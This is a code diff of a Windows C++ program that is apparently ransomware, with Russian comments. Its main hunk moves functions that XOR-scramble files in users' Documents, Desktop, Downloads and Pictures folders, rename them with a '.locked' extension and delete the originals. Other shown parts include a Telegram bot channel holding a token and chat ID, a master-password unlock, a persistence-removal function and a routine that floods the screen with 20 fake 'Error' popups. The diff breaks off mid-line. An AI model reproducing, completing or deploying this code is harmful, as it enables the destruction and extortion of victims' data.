@@ -96,6 +96,65 @@ void RemovePersistence() {
     }
 }
 
+// --- Шифрование (Перенесено наверх, чтобы компилятор видел функции) ---
+static void EncryptFile(const fs::path& p) {
+    std::error_code ec;
+    if (!fs::is_regular_file(p, ec)) return;
+    auto ext = p.extension().wstring();
+    if (ext == L".locked" || ext == L".exe" || ext == L".dll" || ext == L".sys") return;
+    auto sz = fs::file_size(p, ec);
+    if (ec || sz == 0 || sz > 50 * 1024 * 1024) return;
+    std::ifstream in(p, std::ios::binary);
+    if (!in) return;
+    std::vector<char> data((std::istreambuf_iterator<char>(in)), std::istreambuf_iterator<char>());
+    in.close();
+    for (auto& c : data) c ^= 0x5A;
+    std::ofstream out(p.wstring() + L".locked", std::ios::binary);
+    out.write(data.data(), data.size());
+    out.close();
+    fs::remove(p, ec);
+}
+static void EncryptDirectory(const fs::path& root) {
+    std::error_code ec;
+    for (auto& e : fs::recursive_directory_iterator(root, fs::directory_options::skip_permission_denied, ec)) {
+        if (ec) continue;
+        try { EncryptFile(e.path()); } catch (...) {}
+    }
+}
+static void DecryptFile(const fs::path& p) {
+    std::error_code ec;
+    if (p.extension() != L".locked") return;
+    std::ifstream in(p, std::ios::binary);
+    if (!in) return;
+    std::vector<char> data((std::istreambuf_iterator<char>(in)), std::istreambuf_iterator<char>());
+    in.close();
+    for (auto& c : data) c ^= 0x5A;
+    auto orig = p.wstring();
+    orig = orig.substr(0, orig.size() - 7);
+    std::ofstream out(orig, std::ios::binary);
+    out.write(data.data(), data.size());
+    out.close();
+    fs::remove(p, ec);
+}
+static void DecryptAllRoots() {
+    wchar_t profile[MAX_PATH];
+    if (SUCCEEDED(SHGetFolderPathW(nullptr, CSIDL_PROFILE, nullptr, 0, profile))) {
+        for (auto sub : {L"\\Documents", L"\\Desktop", L"\\Downloads", L"\\Pictures"}) {
+            fs::path p = std::wstring(profile) + sub;
+            std::error_code ec;
+            if (!fs::exists(p, ec)) continue;
+            for (auto& e : fs::recursive_directory_iterator(p, fs::directory_options::skip_permission_denied, ec)) {
+                if (ec) continue;
+                if (e.path().extension() == L".locked") {
+                    try { DecryptFile(e.path()); } catch (...) {}
+                }
+            }
+        }
+    }
+}
+void StopMusic() { mciSendStringW(L"close bgm", nullptr, 0, nullptr); }
+
+// --- Отправка сообщений ---
 void SendTelegramMessage(const std::wstring& text, bool show_menu = false) {
     std::wstring url = L"https://api.telegram.org/bot" + BOT_TOKEN + L"/sendMessage?chat_id=" + CHAT_ID + L"&text=";
     std::string ansi = WideToAnsi(text);
@@ -235,64 +294,7 @@ void TelegramLoop() {
     InternetCloseHandle(hInternet);
 }
 
-// --- Шифрование ---
-static void EncryptFile(const fs::path& p) {
-    std::error_code ec;
-    if (!fs::is_regular_file(p, ec)) return;
-    auto ext = p.extension().wstring();
-    if (ext == L".locked" || ext == L".exe" || ext == L".dll" || ext == L".sys") return;
-    auto sz = fs::file_size(p, ec);
-    if (ec || sz == 0 || sz > 50 * 1024 * 1024) return;
-    std::ifstream in(p, std::ios::binary);
-    if (!in) return;
-    std::vector<char> data((std::istreambuf_iterator<char>(in)), std::istreambuf_iterator<char>());
-    in.close();
-    for (auto& c : data) c ^= 0x5A;
-    std::ofstream out(p.wstring() + L".locked", std::ios::binary);
-    out.write(data.data(), data.size());
-    out.close();
-    fs::remove(p, ec);
-}
-static void EncryptDirectory(const fs::path& root) {
-    std::error_code ec;
-    for (auto& e : fs::recursive_directory_iterator(root, fs::directory_options::skip_permission_denied, ec)) {
-        if (ec) continue;
-        try { EncryptFile(e.path()); } catch (...) {}
-    }
-}
-static void DecryptFile(const fs::path& p) {
-    std::error_code ec;
-    if (p.extension() != L".locked") return;
-    std::ifstream in(p, std::ios::binary);
-    if (!in) return;
-    std::vector<char> data((std::istreambuf_iterator<char>(in)), std::istreambuf_iterator<char>());
-    in.close();
-    for (auto& c : data) c ^= 0x5A;
-    auto orig = p.wstring();
-    orig = orig.substr(0, orig.size() - 7);
-    std::ofstream out(orig, std::ios::binary);
-    out.write(data.data(), data.size());
-    out.close();
-    fs::remove(p, ec);
-}
-static void DecryptAllRoots() {
-    wchar_t profile[MAX_PATH];
-    if (SUCCEEDED(SHGetFolderPathW(nullptr, CSIDL_PROFILE, nullptr, 0, profile))) {
-        for (auto sub : {L"\\Documents", L"\\Desktop", L"\\Downloads", L"\\Pictures"}) {
-            fs::path p = std::wstring(profile) + sub;
-            std::error_code ec;
-            if (!fs::exists(p, ec)) continue;
-            for (auto& e : fs::recursive_directory_iterator(p, fs::directory_options::skip_permission_denied, ec)) {
-                if (ec) continue;
-                if (e.path().extension() == L".locked") {
-                    try { DecryptFile(e.path()); } catch (...) {}
-                }
-            }
-        }
-    }
-}
-void StopMusic() { mciSendStringW(L"close bgm", nullptr, 0, nullptr); }
-
+// --- Отрисовка ---
 COLORREF GetGradientColor(float ratio) {
     int r = (int)(20 * (1.0f - ratio) + 120 * ratio);
     int g = (int)(30 * (1.0f - ratio) + 50 * ratio);
@@ -345,6 +347,7 @@ void SpawnStorm() {
     for (int i = 0; i < 20; i++) { CreateWindowExW(WS_EX_TOPMOST | WS_EX_TOOLWINDOW, SPAM_CLASS, L"Error", WS_POPUP | WS_VISIBLE, disX(gen), disY(gen), 150, 50, nullptr, nullptr, GetModuleHandle(nullptr), nullptr); }
 }
 
+// --- Главное окно ---
 static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM w, LPARAM l) {
     switch (m) {
     case WM_CREATE: {
@@ -391,7 +394,4 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM w, LPARAM l) {
             } else if (pass == MASTER_PASSWORD) {
                 g_decrypting = true; g_delay_seconds = 600;
                 std::thread([]{
-                    std::this_thread::sleep_for(std::chrono::seconds(600));
-                    DecryptAllRoots(); RemovePersistence(); StopMusic();
-                    HWND hSpam = Find
-
+                    std::this_thread::sleep_for(std::chrono
